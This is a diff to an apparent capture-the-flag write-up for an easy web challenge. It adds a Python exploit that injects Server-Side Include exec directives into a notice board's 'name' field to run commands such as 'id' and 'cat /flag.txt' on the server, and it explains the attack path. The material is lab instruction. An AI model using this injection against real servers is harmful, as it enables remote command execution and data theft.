@@ -65,6 +65,52 @@ The "Posted by ..." byline then shows the content of `/flag.txt`.
 python exploit.py https://<instance>.mystery-challenges.webverselabs-pro.com
 ```
 
+{% raw %}
+```python
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+Exploit A-Z - Challenge "Tockerry" (Hack The Holiday's 2026, EASY)
+------------------------------------------------------------------
+Panneau d'affichage de village. Les annonces sont rendues dans des pages
+.shtml (Server-Side Includes actives). Le champ `name` ("Posted by ...") est
+inclus dans la page SANS filtrage -> INJECTION SSI : une directive
+<!--#exec cmd="..." --> est executee par le serveur. On lit /flag.txt via
+<!--#exec cmd="cat /flag.txt" -->, dont la sortie remplace "Posted by".
+
+Usage : python exploit.py https://<instance>...
+"""
+import sys, re, html, requests
+
+BASE = sys.argv[1].rstrip("/") if len(sys.argv) > 1 else "http://localhost"
+
+def run(cmd, title="probe"):
+    name = f'<!--#exec cmd="{cmd}" -->'
+    r = requests.post(BASE + "/post.php",
+                      data={"title": title, "message": "x", "name": name},
+                      allow_redirects=False, timeout=30)
+    loc = r.headers.get("Location")
+    if not loc:
+        return f"(pas de redirection : {r.status_code})"
+    page = requests.get(BASE + loc, timeout=30).text
+    i = page.find("Posted by ")
+    if i < 0:
+        return "(byline introuvable)"
+    out = page[i + len("Posted by "):page.find("</p>", i)]
+    return html.unescape(out).strip()
+
+def main():
+    print("[*] id   :", run("id"))
+    print("[*] ls /  :", run("ls -la /")[:200])
+    out = run("cat /flag.txt")
+    m = re.search(r"WEBVERSE\{[^}]+\}", out)
+    print("\n[+] FLAG :", m.group(0) if m else out)
+
+if __name__ == "__main__":
+    main()
+```
+{% endraw %}
+
 ### Analysis
 
 **The attack path, end to end.** Notices are rendered in `.shtml` pages where Server-Side Includes are active. A notice's `name` field is reinserted into the SSI page without filtering and shown in "Posted by ...". So we submit a name containing the directive `<!--#exec cmd="id" -->`, which the server runs before sending the page: the byline shows the command output. We then replace `id` with `cat /flag.txt` and the flag appears in the byline.
